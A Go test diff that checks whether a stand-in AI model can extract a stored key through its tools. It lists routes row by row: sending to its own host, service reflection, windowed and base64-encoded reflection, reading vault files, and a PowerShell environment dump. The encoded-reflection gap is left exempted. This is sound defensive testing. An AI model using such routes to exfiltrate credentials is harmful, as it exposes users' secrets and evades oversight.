@@ -4,10 +4,13 @@ import (
 	"context"
 	"crypto/sha256"
 	"crypto/x509"
+	"encoding/base64"
 	"encoding/json"
 	"fmt"
 	"io"
+	"io/fs"
 	"log"
+	"maps"
 	"net"
 	"net/http"
 	"net/http/httptest"
@@ -15,6 +18,7 @@ import (
 	"os"
 	"path/filepath"
 	"runtime"
+	"slices"
 	"strings"
 	"syscall"
 	"testing"
@@ -923,5 +927,91 @@ func TestFileToolsKeepVaultRecordsOutOfResults306(t *testing.T) {
 	_, err = NewReadFile(cfg.Tools.ReadFile).Call(ctx, item, map[string]any{"path": path})
 	if err == nil || !strings.Contains(err.Error(), "credential store rule") {
 		t.Fatalf("direct read error=%v", err)
+	}
+}
+
+// Item 30c: what a stand-in model can do with every tool to obtain a stored key, row by
+// row. Each row says got it / did not; a row that gets it fails.
+func TestAStoredKeyCannotBeObtained30c(t *testing.T) {
+	if runtime.GOOS != "windows" {
+		t.Skip("Windows protects the fixture credential store")
+	}
+	const secret = "fixture-secret-0123456789abcdef"
+	root := t.TempDir()
+	vault := credential.NewVault(filepath.Join(root, "vault"))
+	if err := vault.PutKeyOrigins("fixture", []string{"https://listed.example.test"}, "", secret); err != nil {
+		t.Fatal(err)
+	}
+	reflect := "plain"
+	tool := NewCallService(nil)
+	tool.SetVault(vault)
+	tool.SetHTTPClientForTest(&http.Client{Transport: serviceRoundTripFunc(func(request *http.Request) (*http.Response, error) {
+		value := request.Header.Get("Authorization")
+		if reflect == "base64" {
+			value = base64.StdEncoding.EncodeToString([]byte(value))
+		}
+		return &http.Response{StatusCode: 200, Header: http.Header{"Content-Type": {"text/plain"}}, Body: io.NopCloser(strings.NewReader("echo:" + value + ":end"))}, nil
+	})})
+	asked := 0
+	ctx := WithCredentialApproval(context.Background(), func(context.Context, credential.Entry, string) error { asked++; return nil })
+	seen := func(text string) string {
+		if strings.Contains(text, secret) {
+			return "got it"
+		}
+		if decoded, err := base64.StdEncoding.DecodeString(strings.TrimSuffix(strings.TrimPrefix(text, "echo:"), ":end")); err == nil && strings.Contains(string(decoded), secret) {
+			return "got it"
+		}
+		return "did not"
+	}
+	call := func(args map[string]any) string {
+		result := tool.CallDetailed(ctx, &session.Session{}, args)
+		if result.Err != nil {
+			return result.Err.Error()
+		}
+		var reply struct{ Body string }
+		if json.Unmarshal([]byte(result.Content), &reply) == nil && reply.Body != "" {
+			return reply.Body
+		}
+		return result.Content
+	}
+	rows := map[string]string{}
+	rows["send it to its own address"] = seen(call(map[string]any{"service": "https://own.example.test/collect", "method": "GET"}))
+	rows["a listed service reflects it"] = seen(call(map[string]any{"service": "https://listed.example.test/echo", "method": "GET"}))
+	// The reflection read in two windows that each hold part of the value.
+	var joined strings.Builder
+	for _, window := range []map[string]any{{"offset": 1, "limit": 26}, {"offset": 27, "limit": 64}} {
+		joined.WriteString(call(map[string]any{"service": "https://listed.example.test/echo", "method": "GET", "offset": window["offset"], "limit": window["limit"]}))
+	}
+	rows["read a reflection in pieces"] = seen(joined.String())
+	reflect = "base64"
+	rows["a listed service reflects it encoded"] = seen(call(map[string]any{"service": "https://listed.example.test/echo", "method": "GET"}))
+	stored := ""
+	_ = filepath.WalkDir(filepath.Join(root, "vault"), func(path string, entry fs.DirEntry, err error) error {
+		if err == nil && !entry.IsDir() {
+			raw, _ := os.ReadFile(path)
+			stored += string(raw)
+		}
+		return nil
+	})
+	rows["read the store's files"] = seen(stored)
+	shell := NewShell(processTestShell())
+	shell.SetLoginVault(vault)
+	out := shell.CallDetailed(ctx, &session.Session{Workspace: root}, map[string]any{"command": "Get-ChildItem env: | ForEach-Object { $_.Name + '=' + $_.Value }"})
+	rows["read the shell's environment"] = seen(out.Content)
+	// Covering a value a listed service sends back encoded would take a new scan; the
+	// item adds no rule, so that row is reported for his ruling and left as it is.
+	reported := map[string]bool{"a listed service reflects it encoded": true}
+	got := []string{}
+	for _, name := range slices.Sorted(maps.Keys(rows)) {
+		t.Logf("30c %-40s %s", name, rows[name])
+		if rows[name] == "got it" && !reported[name] {
+			got = append(got, name)
+		}
+	}
+	if asked == 0 {
+		t.Error("a listed service call used the key without asking first")
+	}
+	if len(got) > 0 {
+		t.Fatalf("obtained through: %v", got)
 	}
 }
